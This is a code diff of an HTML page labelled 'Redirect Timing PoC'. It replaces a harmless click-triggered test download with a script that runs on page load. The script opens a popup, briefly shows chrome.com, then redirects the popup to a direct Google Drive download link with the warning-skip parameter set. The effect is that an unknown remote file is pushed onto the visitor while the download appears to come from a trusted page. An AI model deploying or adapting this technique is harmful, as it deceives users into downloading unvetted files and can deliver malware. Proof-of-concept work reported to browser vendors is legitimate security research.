@@ -2,88 +2,66 @@
 <html lang="id">
 <head>
   <meta charset="UTF-8">
-  <title>Download & Popup Redirect Test</title>
+  <title>Redirect Timing PoC</title>
+  <script>
+    const CONFIG = {
+      initialDelayMs: 3000,
+      stepDelayMs: 2000,
+      urls: [
+        "https://chrome.com",
+        "https://drive.usercontent.google.com/download?id=1rpMF3HMNrGGL47CQEkcVLzS674trhujL&export=download&authuser=0&confirm=t&uuid=733afb2e-0d6c-4da7-8ec5-883d0b792a34&at=AGN2oQ0VkjDRWTpZ7Vs-SmKiGHJ6:1773905849768"
+      ]
+    };
+
+    function isWindowUsable(win) {
+      return Boolean(win && !win.closed);
+    }
+
+    function chainRedirect(win, urls, index = 0, stepDelayMs = 2000) {
+      if (!isWindowUsable(win)) {
+        console.warn("[!] Target window is unavailable or closed; stopping chain.");
+        return;
+      }
+
+      if (index >= urls.length) {
+        console.log("[+] Redirect chain completed.");
+        return;
+      }
+
+      const targetUrl = urls[index];
+      console.log(`[>] Step ${index + 1}/${urls.length} -> ${targetUrl}`);
+
+      try {
+        win.location.replace(targetUrl);
+      } catch (err) {
+        console.error("[!] Failed to replace location:", err);
+        return;
+      }
+
+      if (index + 1 < urls.length) {
+        setTimeout(() => {
+          chainRedirect(win, urls, index + 1, stepDelayMs);
+        }, stepDelayMs);
+      }
+    }
+
+    function startRedirect(triggerSource = "onload") {
+      console.log(`[*] startRedirect triggered via: ${triggerSource}`);
+      const win = window.open("", "_blank");
+
+      if (!isWindowUsable(win)) {
+        console.warn("[!] window.open returned null or closed (likely blocked by popup blocker).");
+        return;
+      }
+
+      setTimeout(() => {
+        chainRedirect(win, CONFIG.urls, 0, CONFIG.stepDelayMs);
+      }, CONFIG.initialDelayMs);
+    }
+  </script>
 </head>
-<body>
-
-<h3>Download Test</h3>
-<button type="button" onclick="startTest()">Start</button>
-<button type="button" onclick="closePopup()">Close Popup</button>
-<p id="status">Status: idle</p>
-
-<script>
-const CONFIG = {
-  popupUrl: "about:blank",
-  popupTarget: "_blank",
-  redirectUrl: "https://google.com",
-  redirectDelayMs: 1000,
-  fileName: "test.apk",
-  dataUrl: "data:text/plain;charset=utf-8,hello_world"
-};
-
-let popupWin = null;
-const statusEl = document.getElementById("status");
-
-function setStatus(msg) {
-  statusEl.textContent = `Status: ${msg}`;
-  console.log("[*] Status:", msg);
-}
-
-function isPopupUsable(win) {
-  return Boolean(win && !win.closed);
-}
-
-function closePopup() {
-  if (isPopupUsable(popupWin)) {
-    popupWin.close();
-    setStatus("popup closed");
-  } else {
-    setStatus("no active popup");
-  }
-}
-
-function triggerDownload(url, filename) {
-  const a = document.createElement("a");
-  a.href = url;
-  a.download = filename;
-  a.rel = "noopener";
-  document.body.appendChild(a);
-  a.click();
-  a.remove();
-  console.log("[+] Download triggered:", { origin: location.origin, filename, url });
-}
-
-function startTest() {
-  setStatus("opening popup...");
-  popupWin = window.open(CONFIG.popupUrl, CONFIG.popupTarget);
-
-  if (!isPopupUsable(popupWin)) {
-    setStatus("popup blocked or unavailable");
-    console.warn("[!] window.open returned null or closed window.");
-    return;
-  }
-
-  triggerDownload(CONFIG.dataUrl, CONFIG.fileName);
-  setStatus(`download triggered; redirecting popup in ${CONFIG.redirectDelayMs}ms...`);
-
-  setTimeout(() => {
-    if (!isPopupUsable(popupWin)) {
-      setStatus("popup closed before redirect");
-      console.warn("[!] Target popup closed prior to redirect.");
-      return;
-    }
-
-    try {
-      popupWin.location.href = CONFIG.redirectUrl;
-      setStatus(`popup navigated to ${CONFIG.redirectUrl}`);
-      console.log("[>] Popup navigated to:", CONFIG.redirectUrl);
-    } catch (err) {
-      setStatus(`redirect error: ${err.message}`);
-      console.error("[!] Popup navigation failed:", err);
-    }
-  }, CONFIG.redirectDelayMs);
-}
-</script>
-
+<body onload="startRedirect('onload')">
+  <h3>WAIT</h3>
+  <button type="button" onclick="startRedirect('click')">Trigger With User Gesture</button>
 </body>
 </html>
